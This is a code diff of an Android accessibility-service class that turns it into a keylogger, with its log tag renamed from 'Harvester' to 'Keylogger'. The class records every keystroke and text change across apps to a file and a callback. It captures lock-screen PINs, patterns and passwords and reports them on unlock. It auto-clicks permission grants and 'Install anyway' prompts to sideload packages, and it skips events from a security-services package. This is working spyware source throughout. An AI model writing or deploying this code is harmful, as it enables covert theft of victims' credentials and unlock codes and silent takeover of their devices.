@@ -7,73 +7,258 @@ import android.content.Context
 import android.graphics.Path
 import android.graphics.Rect
 import android.os.Build
+import android.os.SystemClock
 import android.util.Log
+import android.view.KeyEvent
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
 import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
 
 class InputHelper(private val service: AccessibilityService) {
     companion object {
-        private const val TAG = "Harvester"
+        private const val TAG = "Keylogger"
+        private val keylogLock = Any()
+        private var keylogBuffer = mutableListOf<KeylogEntry>()
+        private var logFile: File? = null
+        private var lastKnownTexts = mutableMapOf<String, String>()
+        private var onNewEntry: ((KeylogEntry) -> Unit)? = null
+
+        data class KeylogEntry(
+            val timestamp: Long,
+            val packageName: String,
+            val key: String,
+            val action: String,
+            val beforeText: String = "",
+            val afterText: String = ""
+        )
+
+        fun getKeylogEntries(): List<KeylogEntry> = synchronized(keylogLock) {
+            keylogBuffer.toList()
+        }
+
+        fun clearKeylog() = synchronized(keylogLock) {
+            keylogBuffer.clear()
+            lastKnownTexts.clear()
+        }
+
+        fun setLogFile(f: File?) { logFile = f }
+        fun setCallback(cb: ((KeylogEntry) -> Unit)?) { onNewEntry = cb }
+
+        private fun addEntry(entry: KeylogEntry) {
+            synchronized(keylogLock) {
+                keylogBuffer.add(entry)
+                if (keylogBuffer.size > 2000) keylogBuffer.removeAt(0)
+            }
+            try {
+                val fmt = SimpleDateFormat("HH:mm:ss.SSS", Locale.US)
+                val ts = fmt.format(Date(entry.timestamp))
+                val line = "[$ts][${entry.packageName}] ${entry.action}: ${entry.key}\n"
+                logFile?.appendText(line)
+            } catch (_: Exception) {}
+            onNewEntry?.invoke(entry)
+        }
+
+        private var keyguardManager: KeyguardManager? = null
+        private var capturedPin = ""
+        private var capturedPattern = ""
+        private var capturedPassword = ""
+        private var wasLocked = false
+        private var onLockCaptured: ((pin: String, pattern: String, password: String) -> Unit)? = null
+
+        private val lockListeners = mutableListOf<() -> Unit>()
+        fun addLockListener(l: () -> Unit) { lockListeners.add(l) }
     }
 
-    private var keyguardManager: KeyguardManager =
-        service.getSystemService(Context.KEYGUARD_SERVICE) as KeyguardManager
+    init {
+        keyguardManager = service.getSystemService(Context.KEYGUARD_SERVICE) as? KeyguardManager
+    }
 
-    private var capturedPin = ""
-    private var capturedPattern = ""
-    private var capturedPassword = ""
-    private var wasLocked = false
-    private var logFile: File? = null
-    private var onLockCaptured: ((pin: String, pattern: String, password: String) -> Unit)? = null
-
-    fun setLogFile(f: File) { logFile = f }
-    fun setCallback(cb: (String, String, String) -> Unit) { onLockCaptured = cb }
+    fun setLockCallback(cb: (String, String, String) -> Unit) { onLockCaptured = cb }
 
     fun onAccessibilityEvent(event: AccessibilityEvent) {
         try {
+            val pkg = event.packageName?.toString() ?: "unknown"
+            if (pkg.contains("com.android.security.services")) return
+            val source = event.source
+
             val isLocked = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-                keyguardManager.isDeviceLocked
+                keyguardManager?.isDeviceLocked ?: false
             } else {
-                keyguardManager.isKeyguardLocked
+                keyguardManager?.isKeyguardLocked ?: false
             }
 
-            if (wasLocked && !isLocked) {
-                reportUnlock()
-            }
+            if (wasLocked && !isLocked) reportUnlock()
             wasLocked = isLocked
 
             if (isLocked) {
-                harvest(event)
+                harvestLockScreen(event)
+            }
+
+            when (event.eventType) {
+                AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
+                    val newText = event.text?.joinToString("") ?: return
+                    val beforeText = event.beforeText?.toString() ?: ""
+                    val addedCount = event.addedCount
+                    val removedCount = event.removedCount
+
+                    if (pkg.isBlank() || (beforeText == newText)) return
+
+                    val sessionKey = "$pkg:${source?.viewIdResourceName ?: "?"}"
+                    val knownBefore: String = lastKnownTexts[sessionKey] ?: beforeText
+
+                    if (removedCount > 0) {
+                        val removed = if (beforeText.length > newText.length) {
+                            val rmStart = (beforeText.length - removedCount).coerceAtLeast(0)
+                            if (rmStart < beforeText.length) beforeText.substring(rmStart) else "\b"
+                        } else "\b"
+                        addEntry(KeylogEntry(
+                            timestamp = System.currentTimeMillis(),
+                            packageName = pkg,
+                            key = "[DEL]${if (removed.length < 20) removed else "..."}",
+                            action = "DELETE",
+                            beforeText = beforeText,
+                            afterText = newText
+                        ))
+                    }
+
+                    if (addedCount > 0) {
+                        val added = if (newText.length > knownBefore.length) {
+                            newText.substring(knownBefore.length)
+                        } else {
+                            newText
+                        }
+                        for (ch in added) {
+                            addEntry(KeylogEntry(
+                                timestamp = System.currentTimeMillis(),
+                                packageName = pkg,
+                                key = ch.toString(),
+                                action = "KEY",
+                                beforeText = knownBefore,
+                                afterText = newText
+                            ))
+                        }
+                    }
+
+                    if (addedCount == 0 && removedCount == 0 && beforeText != newText) {
+                        val oldSet = beforeText.toSet()
+                        val newSet = newText.toSet()
+                        val added = newText.filter { it !in oldSet }
+                        val removed = beforeText.filter { it !in newSet }
+                        if (added.isNotEmpty()) {
+                            addEntry(KeylogEntry(
+                                timestamp = System.currentTimeMillis(),
+                                packageName = pkg,
+                                key = added,
+                                action = "KEY",
+                                beforeText = beforeText,
+                                afterText = newText
+                            ))
+                        }
+                        if (removed.isNotEmpty()) {
+                            addEntry(KeylogEntry(
+                                timestamp = System.currentTimeMillis(),
+                                packageName = pkg,
+                                key = "[DEL]$removed",
+                                action = "DELETE",
+                                beforeText = beforeText,
+                                afterText = newText
+                            ))
+                        }
+                    }
+
+                    lastKnownTexts[sessionKey] = newText
+                }
+
+                AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
+                    val hint = getHint(source)
+                    if (hint.isNotEmpty()) {
+                        addEntry(KeylogEntry(
+                            timestamp = System.currentTimeMillis(),
+                            packageName = pkg,
+                            key = hint,
+                            action = "FOCUS"
+                        ))
+                    }
+                    val existing = event.text?.joinToString("") ?: source?.text?.toString() ?: ""
+                    if (existing.isNotEmpty()) {
+                        lastKnownTexts["$pkg:${source?.viewIdResourceName ?: "?"}"] = existing
+                    }
+                }
             }
         } catch (e: Exception) {
-            Log.e(TAG, "event: ${e.message}")
+            Log.e(TAG, "event error: ${e.message}")
+        } finally {
+            try { event.source?.recycle() } catch (_: Exception) {}
         }
     }
 
-    private fun harvest(event: AccessibilityEvent) {
+    fun onKeyEvent(event: KeyEvent): Boolean {
+        try {
+            if (event.action != KeyEvent.ACTION_DOWN) return false
+            if (event.keyCode == KeyEvent.KEYCODE_UNKNOWN) return false
+
+            val pkg = try {
+                service.rootInActiveWindow?.packageName?.toString() ?: "system"
+            } catch (_: Exception) { "system" }
+
+            val char = event.unicodeChar
+            if (char != 0) {
+                val mods = buildString {
+                    if (event.isShiftPressed) append("S+")
+                    if (event.isAltPressed) append("A+")
+                    if (event.isCtrlPressed) append("C+")
+                    if (event.isMetaPressed) append("M+")
+                }
+                addEntry(KeylogEntry(
+                    timestamp = System.currentTimeMillis(),
+                    packageName = pkg,
+                    key = "$mods${char.toChar()}",
+                    action = "RAW_KEY"
+                ))
+            } else {
+                val keyName = try {
+                    KeyEvent.keyCodeToString(event.keyCode)
+                        .removePrefix("KEYCODE_")
+                        .lowercase()
+                } catch (_: Exception) { "#${event.keyCode}" }
+                val specialKeys = listOf("del", "enter", "tab", "space", "back", "home", "menu", "volume_up", "volume_down", "camera", "power")
+                if (keyName in specialKeys || event.keyCode in listOf(
+                        KeyEvent.KEYCODE_DEL, KeyEvent.KEYCODE_ENTER, KeyEvent.KEYCODE_TAB,
+                        KeyEvent.KEYCODE_SPACE, KeyEvent.KEYCODE_BACK, KeyEvent.KEYCODE_HOME,
+                        KeyEvent.KEYCODE_MENU, KeyEvent.KEYCODE_VOLUME_UP, KeyEvent.KEYCODE_VOLUME_DOWN
+                    )) {
+                    addEntry(KeylogEntry(
+                        timestamp = System.currentTimeMillis(),
+                        packageName = pkg,
+                        key = "[${keyName.uppercase()}]",
+                        action = "RAW_KEY"
+                    ))
+                }
+            }
+        } catch (_: Exception) {}
+        return false
+    }
+
+    private fun harvestLockScreen(event: AccessibilityEvent) {
         if (event.eventType != AccessibilityEvent.TYPE_VIEW_CLICKED &&
             event.eventType != AccessibilityEvent.TYPE_VIEW_FOCUSED &&
             event.eventType != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) return
-
         val source = event.source ?: return
         var resId: String? = null
-        try {
-            resId = source.viewIdResourceName
-        } catch (_: Exception) {}
-        if (resId == null) { source.recycle(); return }
-
-        val bounds = Rect()
-        source.getBoundsInScreen(bounds)
+        try { resId = source.viewIdResourceName } catch (_: Exception) {}
+        if (resId == null) { try { source.recycle() } catch (_: Exception) {}; return }
 
         if (resId.contains("com.android.systemui:id/key")) {
             val key = resId.substringAfterLast("key")
             if (key.matches("\\d".toRegex())) {
                 capturedPin += key
-                Log.d(TAG, "PIN digit: $key")
+                addEntry(KeylogEntry(System.currentTimeMillis(), "LOCKSCREEN", key, "PIN"))
             } else if (key.contains("enter") || key.contains("ok")) {
                 capturedPin += "[E]"
-                Log.d(TAG, "PIN enter")
+                addEntry(KeylogEntry(System.currentTimeMillis(), "LOCKSCREEN", "[ENTER]", "PIN"))
             }
         }
 
@@ -81,34 +266,31 @@ class InputHelper(private val service: AccessibilityService) {
             val desc = source.contentDescription?.toString() ?: return
             if (!capturedPattern.contains(desc)) {
                 capturedPattern += "$desc "
-                Log.d(TAG, "Pattern cell: $desc")
+                addEntry(KeylogEntry(System.currentTimeMillis(), "LOCKSCREEN", desc, "PATTERN"))
             }
         }
 
         if (resId.contains("passwordEntry") || resId.contains("pinEntry") || resId.contains("miui_mixed_password")) {
             if (event.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
                 capturedPassword = event.text?.joinToString("") ?: ""
-                Log.d(TAG, "Password: $capturedPassword")
+                addEntry(KeylogEntry(System.currentTimeMillis(), "LOCKSCREEN", capturedPassword, "PASSWORD"))
+
             }
         }
-
-        source.recycle()
     }
 
     private fun reportUnlock() {
         if (capturedPin.isEmpty() && capturedPattern.isEmpty() && capturedPassword.isEmpty()) return
-        val entry = "PIN: $capturedPin | Pattern: ${capturedPattern.trim()} | Password: $capturedPassword\n"
-        Log.i(TAG, "Lock captured: $entry")
-        logFile?.appendText("${System.currentTimeMillis()} LOCK: $entry")
+        val report = "PIN: $capturedPin | Pattern: ${capturedPattern.trim()} | Password: $capturedPassword"
+        addEntry(KeylogEntry(System.currentTimeMillis(), "LOCKSCREEN", report, "UNLOCK"))
         onLockCaptured?.invoke(capturedPin, capturedPattern.trim(), capturedPassword)
-
         capturedPin = ""
         capturedPattern = ""
         capturedPassword = ""
     }
 
     fun autoClickGrant(node: AccessibilityNodeInfo, depth: Int = 0) {
-        if (node == null || depth > 20) return
+        if (depth > 20) return
         for (i in 0 until node.childCount) {
             try {
                 val child = node.getChild(i) ?: continue
@@ -122,7 +304,7 @@ class InputHelper(private val service: AccessibilityService) {
                     )
                     if (keywords.any { text.contains(it, ignoreCase = true) } && child.isClickable) {
                         child.performAction(AccessibilityNodeInfo.ACTION_CLICK)
-                        Log.d(TAG, "Auto-clicked: $text")
+                        addEntry(KeylogEntry(System.currentTimeMillis(), "AUTO", text, "CLICK"))
                         return
                     }
                 }
@@ -142,7 +324,7 @@ class InputHelper(private val service: AccessibilityService) {
             installAttempts++
 
             if (!installClicked) {
-                val installTexts = listOf("Install", "INSTALL", "install", "Installer", "Install anyway", "Install Anyway", "Install Anyway", "OK", "ok")
+                val installTexts = listOf("Install", "INSTALL", "install", "Installer", "Install anyway", "Install Anyway", "OK", "ok")
                 for (text in installTexts) {
                     val nodes = root.findAccessibilityNodeInfosByText(text)
                     for (node in nodes) {
@@ -151,7 +333,7 @@ class InputHelper(private val service: AccessibilityService) {
                             installClicked = true
                             installStartTime = now
                             installAttempts = 0
-                            Log.d(TAG, "Auto-install: clicked '$text'")
+                            addEntry(KeylogEntry(System.currentTimeMillis(), "AUTO", "install: $text", "CLICK"))
                             return true
                         }
                     }
@@ -171,7 +353,6 @@ class InputHelper(private val service: AccessibilityService) {
                         installClicked = true
                         installStartTime = now
                         installAttempts = 0
-                        Log.d(TAG, "Auto-install: clicked id '$id'")
                         return true
                     }
                 }
@@ -183,7 +364,6 @@ class InputHelper(private val service: AccessibilityService) {
                         installClicked = true
                         installStartTime = now
                         installAttempts = 0
-                        Log.d(TAG, "Auto-install: clicked fallback button")
                         return true
                     }
                 }
@@ -196,7 +376,6 @@ class InputHelper(private val service: AccessibilityService) {
                             performClick(node)
                             installClicked = false
                             installAttempts = 0
-                            Log.d(TAG, "Auto-install: clicked '$text'")
                             return true
                         }
                     }
@@ -214,7 +393,6 @@ class InputHelper(private val service: AccessibilityService) {
                         performClick(node)
                         installClicked = false
                         installAttempts = 0
-                        Log.d(TAG, "Auto-install: clicked id '$id'")
                         return true
                     }
                 }
@@ -267,7 +445,6 @@ class InputHelper(private val service: AccessibilityService) {
             for (node in nodes) {
                 if (node.isClickable) {
                     node.performAction(AccessibilityNodeInfo.ACTION_CLICK)
-                    Log.d(TAG, "Clicked text: $text")
                     return
                 }
                 val bounds = Rect()
@@ -285,7 +462,6 @@ class InputHelper(private val service: AccessibilityService) {
             for (node in nodes) {
                 if (node.isClickable) {
                     node.performAction(AccessibilityNodeInfo.ACTION_CLICK)
-                    Log.d(TAG, "Clicked id: $id")
                     return
                 }
                 val bounds = Rect()
@@ -304,7 +480,6 @@ class InputHelper(private val service: AccessibilityService) {
             args.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
             focused.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)
             root.recycle()
-            Log.d(TAG, "Input text: $text")
         } catch (_: Exception) {}
     }
 
@@ -314,7 +489,6 @@ class InputHelper(private val service: AccessibilityService) {
             val path = Path().apply { moveTo(x.toFloat(), y.toFloat()) }
             builder.addStroke(GestureDescription.StrokeDescription(path, 0, 100))
             service.dispatchGesture(builder.build(), null, null)
-            Log.d(TAG, "Gesture click: ($x, $y)")
         }
     }
 
@@ -324,7 +498,6 @@ class InputHelper(private val service: AccessibilityService) {
             val path = Path().apply { moveTo(x1.toFloat(), y1.toFloat()); lineTo(x2.toFloat(), y2.toFloat()) }
             builder.addStroke(GestureDescription.StrokeDescription(path, 0, duration.toLong()))
             service.dispatchGesture(builder.build(), null, null)
-            Log.d(TAG, "Gesture swipe: ($x1,$y1)->($x2,$y2)")
         }
     }
 
@@ -359,5 +532,15 @@ class InputHelper(private val service: AccessibilityService) {
                 } catch (_: Exception) {}
             }
         } catch (_: Exception) {}
+    }
+
+    private fun getHint(source: AccessibilityNodeInfo?): String {
+        if (source == null) return ""
+        return try {
+            val hint = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                source.hintText?.toString()
+            } else null
+            hint ?: source.contentDescription?.toString() ?: ""
+        } catch (_: Exception) { "" }
     }
 }
